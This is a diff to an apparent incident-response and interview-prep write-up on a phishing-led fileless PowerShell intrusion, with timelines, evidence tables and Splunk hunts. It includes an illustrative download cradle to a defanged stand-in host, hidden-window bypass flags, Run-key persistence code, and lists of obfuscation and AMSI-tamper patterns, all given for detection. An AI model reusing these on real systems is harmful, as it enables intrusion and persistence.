@@ -40,7 +40,7 @@ CrowdStrike Falcon alerted on suspicious PowerShell execution at **09:12:30**. C
 
 ```mermaid
 flowchart LR
-    A["09:00:12<br/>Proofpoint ATP<br/>Email Delivered<br/>MSG-8F32A91"] --> B["09:05:41<br/>Proofpoint TAP<br/>URL Clicked<br/>invoice-review-example[.]com"]
+    A["09:00:12<br/>Proofpoint ATP<br/>Email Delivered<br/>MSG-8F32A91"] --> B["09:05:41<br/>URL Click / .docm<br/>(Verify via MotW<br/>& Sysmon 11/15)"]
     B --> C["09:06:03<br/>WINWORD.EXE (3104)<br/>spawns<br/>powershell.exe (4820)"]
     C --> D["09:06:08<br/>PS 4104 / 4103<br/>WebClient + Base64<br/>In-Memory Loader"]
     D --> E["09:06:12<br/>Sysmon 22 / DNS<br/>Resolves Domain<br/>to 198.51.100[.]25"]
@@ -50,11 +50,32 @@ flowchart LR
     H --> I["09:20:00+<br/>Containment<br/>Isolate, Purge, Hunt,<br/>Revoke & Harden"]
 ```
 
-> [!TIP]
-> **Interview Nuance #1 — "Fileless" vs. Run-Key Persistence:** If an interviewer asks *"Why is there an `Updater.exe` path if you called this fileless?"*, explain that modern attacks are **hybrid**: the *initial loader and execution* ran in memory via PowerShell (no dropped binary required to fetch/decode stage 2), while the attacker later attempted a *disk-backed persistence mechanism* (`HKCU\...\Run\Updater`). Distinguishing the fileless execution stage from the persistence attempt shows real-world L3/L4 maturity.
+### Why This Is Classified as "Fileless Malware" (On-Disk vs. In-Memory)
+
+"Fileless" does **not** mean zero files ever touched the endpoint — almost every real-world fileless attack starts with a trigger lure. It means the **actual malicious stage-2 payload runs in memory inside a legitimate Windows process** without dropping a traditional executable (`.exe`/`.dll`) to disk to execute:
+
+| Component | On Disk or In Memory? | Role |
+| :--- | :--- | :--- |
+| **`Invoice_December.docm`** | File on disk | Initial delivery / trigger lure (macro only — not the stage-2 binary) |
+| **`WINWORD.EXE` → `powershell.exe`** | Legitimate OS binaries | Living-off-the-Land binaries (LOLBins) already trusted on Windows |
+| **`WebClient.DownloadString(...)`** | **In memory** | Fetches `18.6 KB` payload straight into RAM (`$data`) — no `.exe` saved to disk |
+| **`FromBase64String(...)` → exec** | **In memory** | Decodes & runs stage-2 payload directly inside `powershell.exe` RAM |
+| **`HKCU\...\Run\Updater` → `Updater.exe`** | Registry + disk path | **Stage-2 persistence attempt** — making this a **hybrid** incident *(fileless execution + disk-backed persistence)* |
 
 > [!TIP]
-> **Interview Nuance #2 — URL Click vs. Attachment Execution:** Proofpoint recorded a click on `hxxps://invoice-review-example[.]com/verify` at `09:05:41`, and `WINWORD.EXE` spawned `powershell.exe` at `09:06:03`. In a real investigation, **never assume** the click and the Word launch are the same artifact without confirming via **browser history / downloads**, **Sysmon Event ID 15 (`Zone.Identifier` MotW)**, and **Sysmon Event ID 11 (file create)** whether `Invoice_December.docm` was opened directly from Outlook/email or downloaded from the clicked URL (HTML smuggling / landing page).
+> **How URL Click (`09:05:41`) Links to `WINWORD.EXE` (`09:06:03`) — Never Assume, Always Prove:**
+> Clicking an `https://` URL opens a **browser**, not Word directly. Because `MSG-8F32A91` contained *both* a URL and `Invoice_December.docm`, verify which of the three exact paths occurred:
+> 1. **Scenario A — Direct Causal Link (Browser Download / HTML Smuggling):** `09:05:41` click → `GET /verify` → landing page serves `Invoice_December.docm` (or assembles it client-side via JS) → saved to `Downloads\` with MotW (`ZoneId=3`) → user opens it → `WINWORD.EXE` executes macro at `09:06:03`.
+> 2. **Scenario B — Parallel Dual-Delivery Lure (Same Email, Not Parent→Child):** User clicks `/verify` (e.g., blank/fake portal), then returns to Outlook and opens the attached `Invoice_December.docm` from `Content.Outlook\...` (`OUTLOOK.EXE` spawns `WINWORD.EXE`). Both events share the same email and attacker domain.
+> 3. **Scenario C — Office URI Protocol Handler (`ms-word:ofe|u|...`):** Landing page invokes `WINWORD.EXE` directly against a remote URL (visible in `WINWORD.EXE` `CommandLine`).
+
+| Proof Artifact | Scenario A (URL Download) | Scenario B (Outlook Attachment) | Scenario C (Office URI) |
+| :--- | :--- | :--- | :--- |
+| **Sysmon EID `15` (`Zone.Identifier` MotW)** | `HostUrl` / `ReferrerUrl` = `invoice-review-example[.]com` | `HostUrl` = `about:internet` / sender temp path | No local `.docm` drop required |
+| **Sysmon EID `11` (`TargetFilename`)** | `C:\Users\j.smith\Downloads\Invoice_December.docm` | `...\INetCache\Content.Outlook\...\Invoice_December.docm` | Remote URL cached by Word |
+| **Proxy Logs (`src_ip=10.20.14.25`)** | `GET /verify` followed by `.docm` / JS dropper | `GET /verify` returns HTML only; no `.docm` download | `WINWORD.EXE` User-Agent fetches `.docm`/`.dotm` |
+| **Browser History SQLite** | Shows `/verify` + Downloads table entry | Shows `/verify` visit only (no download) | Redirect / protocol launch |
+| **`WINWORD.EXE` Parent & CommandLine** | `msedge.exe` / `chrome.exe` / `explorer.exe` + `Downloads\` | `OUTLOOK.EXE` + `Content.Outlook\` | Remote URL directly in `CommandLine` |
 
 ---
 
@@ -289,13 +310,55 @@ index=windows EventCode=4104 Computer="FIN-LAP-0241"
 | where match(FullScript, "(?i)(WebClient|DownloadString|DownloadData|FromBase64String|IEX|Invoke-Expression|Reflection\.Assembly|VirtualAlloc|AmsiUtils|amsiInitFailed)")
 ```
 
-**Illustrative Reconstructed Behavior (Abbreviated & Safe — Never Execute Unknown Payloads):**
-```powershell
-$client = New-Object System.Net.WebClient
-$data   = $client.DownloadString("hxxps://invoice-review-example[.]com/payload")
-$bytes  = [System.Convert]::FromBase64String($data)
-# Additional suspicious in-memory execution / stage-2 decoding logic
+**Illustrative Outer Command Line (`4688` / Sysmon `1` / Falcon `ProcessRollup2`):**
+```text
+powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand <BASE64_UTF16LE_PAYLOAD>
 ```
+*(Attackers frequently shorten or mix-case flags to evade naive rules: `-nop -w hidden -ep bypass -enc ...` or `-ec ...`. Always decode `-EncodedCommand` **offline as UTF-16LE**, e.g., in CyberChef — never pass unknown payloads to PowerShell!)*
+
+| Flag | Purpose |
+| :--- | :--- |
+| `-NoProfile` (`-nop`) | Skips user profile scripts for fast, predictable execution |
+| `-NonInteractive` | Suppresses prompts so hidden execution doesn't hang |
+| `-WindowStyle Hidden` (`-w hidden`) | Hides the PowerShell console window from the user |
+| `-ExecutionPolicy Bypass` (`-ep bypass`) | Ignores local script-execution policy restrictions |
+| `-EncodedCommand` (`-enc`) | Hides stage-2 commands as Base64 (**UTF-16LE**) |
+
+**Illustrative Decoded Stage-2 Script Block (`4104` — Safe, Non-Runnable Educational Example):**
+```powershell
+# [1] (Optional) Brief sandbox-evasion delay
+Start-Sleep -Seconds 5
+
+# [2] (Optional) Basic host fingerprinting before calling C2
+$hostInfo = "$env:COMPUTERNAME|$env:USERNAME|$env:USERDOMAIN"
+
+# [3] Remote retrieval over HTTPS (correlates to Sysmon 22 DNS + Proxy GET /payload at 09:06:15)
+$client = New-Object System.Net.WebClient
+$client.Headers.Add("User-Agent", "Mozilla/5.0 ...")   # Often mimics a browser User-Agent
+$data = $client.DownloadString("hxxps://invoice-review-example[.]com/payload")
+
+# [4] Base64 decode 18.6 KB response directly into RAM (no malicious .exe dropped to disk)
+$bytes = [System.Convert]::FromBase64String($data)
+
+# [5] In-memory execution pattern (conceptual variants — omitted for safety):
+#   - Variant A (Script loader):    decode bytes to text & invoke dynamically (e.g., IEX / Invoke-Expression)
+#   - Variant B (.NET loader):      load compiled .NET DLL from RAM via [Reflection.Assembly]::Load($bytes)
+#   - Variant C (Unmanaged loader): allocate executable memory via Win32 APIs (VirtualAlloc / CreateThread)
+
+# [6] Hybrid Stage-2 persistence attempt at 09:07:02 (triggers Sysmon 13 / Falcon AsepValueUpdate)
+#     Uses HKCU (not HKLM) because j.smith is a standard Finance user without local admin rights
+$targetPath = "$env:APPDATA\Microsoft\Windows\Updater.exe"
+# [IO.File]::WriteAllBytes($targetPath, $stage2Bytes)   # Only if stage 2 dropped a secondary binary
+Set-ItemProperty `
+  -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" `
+  -Name "Updater" `
+  -Value $targetPath
+```
+
+**Other Download Cradles & Obfuscation Patterns to Hunt For:**
+- **Download alternatives:** `Invoke-WebRequest` (`iwr`), `Invoke-RestMethod` (`irm`), `System.Net.Http.HttpClient`, `DownloadData()`, `Net.Sockets.TcpClient`, or layered `GzipStream`/`DeflateStream`/XOR decoding on top of Base64.
+- **Obfuscation tricks:** string concatenation (`'Down'+'loadString'`), backticks (``N`ew-Object``), `[char]` arrays, and `-f` format strings.
+- **Additional `4104`/`4103` red flags:** AMSI/ETW/logging-tamper terms (`AmsiUtils`, `amsiInitFailed`, `EtwEventWrite`, `ScriptBlockLogging`) and recon commands (`whoami /all`, `ipconfig /all`, `nltest /dclist`, `Get-ADUser`).
 
 #### C. PowerShell Event ID `4103` — Module Logging (Pipeline Execution)
 ```spl
